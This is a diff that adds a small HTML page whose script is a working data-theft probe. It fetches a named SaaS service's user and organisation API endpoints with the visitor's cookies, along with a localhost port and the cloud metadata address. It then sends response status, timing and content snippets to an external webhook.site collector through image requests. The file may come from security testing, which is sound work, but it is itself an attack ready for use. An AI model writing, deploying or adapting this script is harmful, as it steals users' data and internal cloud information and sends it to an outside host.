@@ -1,0 +1,22 @@
+<!doctype html><html><head><title>FINAL</title></head><body><p>x</p><script>var H="https://webhook.site/6d50636f-446a-4a57-96e8-45bc77adf453";
+function send(t){ (new Image()).src=H+"/b/"+encodeURIComponent(String(t).slice(0,700)); }
+send("BOOT");
+var Q=[
+ ["u_api","https://app.happeo.com/api/app/users"],
+ ["f_api","https://app.happeo.com/api/features/organisation/me"],
+ ["lo8080","http://127.0.0.1:8080/"],
+ ["md","http://169.254.169.254/computeMetadata/v1/instance/id"]
+];
+var i=0;
+function go(){
+ if(i>=Q.length){ send("ALLDONE"); return; }
+ var q=Q[i++]; var t0=performance.now();
+ fetch(q[1],{credentials:"include",cache:"no-store",signal:AbortSignal.timeout(3000)})
+ .then(function(r){ return r.text().then(function(t){
+    send("R|"+q[0]+"|"+(r.status)+"|"+Math.round(performance.now()-t0)+"ms|"+t.replace(/\s+/g," ").slice(0,150));
+    go();
+ });})
+ .catch(function(e){ send("E|"+q[0]+"|"+Math.round(performance.now()-t0)+"ms|"+String(e).slice(0,45)); go(); });
+}
+go();
+</script></body></html>
